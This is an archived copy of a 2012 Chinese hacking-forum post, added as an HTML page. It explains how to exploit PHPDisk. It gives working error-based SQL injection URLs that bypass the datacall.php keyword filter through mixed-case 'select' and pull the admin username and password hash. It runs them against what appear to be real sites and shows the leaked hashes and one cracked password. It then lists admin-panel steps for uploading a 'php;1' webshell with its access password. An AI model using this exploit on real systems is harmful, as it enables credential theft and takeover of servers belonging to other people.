@@ -1,0 +1,183 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+<head>
+
+<meta charset="utf-8">
+
+<title>phpdisk 老漏洞新用法 以及后台拿SHELL办法</title>
+
+<style>
+
+body{
+
+    max-width:960px;
+
+    margin:40px auto;
+
+    font-family:Arial,sans-serif;
+
+    line-height:1.8;
+
+}
+
+img{
+
+    max-width:100%;
+
+}
+
+pre{
+
+    overflow:auto;
+
+}
+
+code{
+
+    background:#f5f5f5;
+
+    padding:2px 5px;
+
+}
+
+.meta{
+
+    color:#666;
+
+    margin-bottom:20px;
+
+}
+
+hr{
+
+    margin:20px 0;
+
+}
+
+</style>
+
+</head>
+
+<body>
+
+<p>
+
+<a href="../index.html">← 返回首页</a>
+
+</p>
+
+<h1>phpdisk 老漏洞新用法 以及后台拿SHELL办法</h1>
+
+<div class="meta">
+
+作者：laozhangyakk
+
+<br>
+
+发布时间：2012-09-15 11:47:01
+
+<br>
+
+浏览：5141
+
+&nbsp;&nbsp;
+
+评论：22
+
+</div>
+
+<hr>
+
+
+                  <!-- Entry content -->
+                    <div class="entry_content">
+<h1 class="entry_title entry-title">phpdisk 老漏洞新用法 以及后台拿SHELL办法</h1>
+</div>
+ <!-- Full meta -->
+                    <div class="full_meta clearfix">
+                        <span class="meta_format"><i class="fa fa-file-text"></i></span>
+<span class="meta_date date updated">2012-09-15 11:47:01</span>
+<span class="meta_comments"><a href="articles-20764.html#comments">22</a></span>
+                        <span class="meta_author"><a href="members-profile-5977.html" title="laozhangyakk" rel="author" class="article-meta-data"><i class="fa fa-user"></i>laozhangyakk</a></span>
+                        <span class="meta_eyes">5141</span>
+                        <span class="meta_thumbs_up">1</span>                                            </div><!-- End Full meta -->
+<div class="entry_content">
+
+                    <div class="dropcap">以前暴出过通杀0DAY<br>
+代码如下 <br>
+/api/datacall.php?type=user&amp;limit=1&amp;order=1 and(select 1 from(select count(*),concat((select (select (select concat(0×27,0x7e,pd_users.username,0×27,0x7e,pd_users.password,0×27,0x7e) from pd_users where userid=1 limit 0,1)) from information_schema.tables limit 0,1),floor(rand(0)*2))x from information_schema.tables group by x)a) and 1=1#&amp;by=and 1=1&amp;limit=1<br>
+漏洞是出在datacall.php的order参数没过滤好 <br>
+<br>
+但是不知道为啥不好用 翻文件找原因之。。。<br>
+<br>
+原来新版本的程序加上了如下过滤<div id="code0"><pre><code class="php">if(!$type || !$order || !$by || !$limit){<br>
+&nbsp; &nbsp; &nbsp; &nbsp; echo 'PHpdisk Datacall Parameter is null or Error!';<br>
+&nbsp; &nbsp; &nbsp; &nbsp; exit;<br>
+}<br>
+$filter_arr = array('select','delete','update','insert');//过滤关键字<br>
+for($i=0;$i&lt;count($filter_arr);$i++){<br>
+&nbsp;&nbsp;if(strpos($order,strtolower($filter_arr[$i]))!==false){//漏洞就出在这了 我想不清楚那程序是不是吃翔长大的 把数组都转换成大写 能有啥用？<br>
+&nbsp; &nbsp; die('PHpdisk Datacall Parameter Error!');<br>
+&nbsp;&nbsp;}<br>
+}</code></pre></div>我们把以前的0DAY改一下<br>
+把select关键字改成SEleCt<br>
+语句如下<br>
+/api/datacall.php?type=user&amp;by=and%201=1&amp;limit=1&amp;order=1 and(sEleCt 1 from(sEleCt count(*),concat((sEleCt (sEleCt (sEleCt concat(0x27,0x7e,pd_users.username,0x27,0x7e,pd_users.password,0x27,0x7e) from pd_users where userid=1 limit 0,1)) from information_schema.tables limit 0,1),floor(rand(0)*2))x from information_schema.tables group by x)a) and 1=1#<br>
+<br>
+漏洞演示<br>
+<br>
+<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fdemo.xxx.com%2F55%2F%2Fapi%2Fdatacall.php%3Ftype%3Duser%26amp%3Bby%3Dand%25201%3D1%26amp%3Blimit%3D1%26amp%3Border%3D1%2520and" target="_blank">http://demo.xxx.com/55//api/datacall.php?type=user&amp;by=and%201=1&amp;limit=1&amp;order=1%20and</a>(sEleCt%201%20from(sEleCt%20count(*),concat((sEleCt%20(sEleCt%20(sEleCt%20concat(0x27,0x7e,pd_users.username,0x27,0x7e,pd_users.password,0x27,0x7e)%20from%20pd_users%20where%20userid=1%20limit%200,1))%20from%20information_schema.tables%20limit%200,1),floor(rand(0)*2))x%20from%20information_schema.tables%20group%20by%20x)a)%20and%201=1#<br>
+成功利用爆出密码<br>
+MySQL Info: Duplicate entry ''~admin'~e10adc3949ba59abbe56e057f20f883e'~1' for key 'group_key' , 1062<br>
+HOW TO GETSHELL？<br>
+官方演示后台好像是做了文章的 进不去&nbsp;&nbsp;我们换个别的站来演示 BAIDUHACK Powered by PHPDisk&nbsp;&nbsp;<br>
+<br>
+ <br>
+<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fymzlk.xxx.com%2F%2Fapi%2Fdatacall.php%3Ftype%3Duser%26amp%3Bby%3Dand%25201%3D1%26amp%3Blimit%3D1%26amp%3Border%3D1%2520and" target="_blank">http://ymzlk.xxx.com//api/datacall.php?type=user&amp;by=and%201=1&amp;limit=1&amp;order=1%20and</a>(sEleCt%201%20from(sEleCt%20count(*),concat((sEleCt%20(sEleCt%20(sEleCt%20concat(0x27,0x7e,pd_users.username,0x27,0x7e,pd_users.password,0x27,0x7e)%20from%20pd_users%20where%20userid=1%20limit%200,1))%20from%20information_schema.tables%20limit%200,1),floor(rand(0)*2))x%20from%20information_schema.tables%20group%20by%20x)a)%20and%201=1#<br>
+<br>
+好 成功爆出账号密码<br>
+<br>
+<div class="quote"><blockquote>MySQL Info: Duplicate entry ''~deathdd'~3a82b73fda0dc40ac27a83fcfabcb995'~1' for key 'group_key' , 1062<br>
+<br>
+deathdd death113</blockquote></div><br>
+
+<br>
+
+<br>
+在首页直接登陆<br>
+登陆成功后点系统管理<br>
+在输入一次我们的密码进去系统管理<br>
+进入总管理后台后<br>
+网站配置-高级选项-可外链的文件名里面添加上php;1<br>
+然后在开启外连<br>
+回到前台 在我的网盘里面上传一个1.php;1的文件<br>
+在系统管理的文件管理里面找到我们刚才上传的那个文件 直接点开 得到SHELL地址<br>
+<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fymzlk.xxx.com%2Ffilestores%2Fdeathdd%2F1.php" target="_blank">http://ymzlk.xxx.com/filestores/deathdd/1.php</a>;1 密码whoami 这样就拿下SHELL了&nbsp;&nbsp;是不是很简单呢？</div>
+</div>
+<!-- End Entry content -->
+<div class="bottom_wrapper">
+                    <!-- Entry categories -->
+            	<div class="entry_tags categories">
+                	<span><i class="fa fa-folder-open"></i> 类别</span>
+<a href="Web-articles.html">Web安全</a></div>
+<!-- End Entry categories -->
+                </div>
+    <div>
+<!-- Panel title -->
+<div class="panel_title">
+        <h4>关于作者</h4>
+    </div>
+</div>
+<!-- Author box -->
+<div class="author_box"><img src="../images/uc_server/images/noavatar_middle.gif" class="dzavatar"><div class="description"><a class="bio" href="members-profile-5977.html"><span>laozhangyakk</span></a><span class="posts">3篇文章</span><span class="posts">15篇回复</span><span class="verify"></span>
+        <p><span class="vcard author"><span class="fn"></span></span></p>
+        <ul class="social_icons">
+                                </ul>
+    </div>
+</div>
+
+
+</body>
+
+</html>
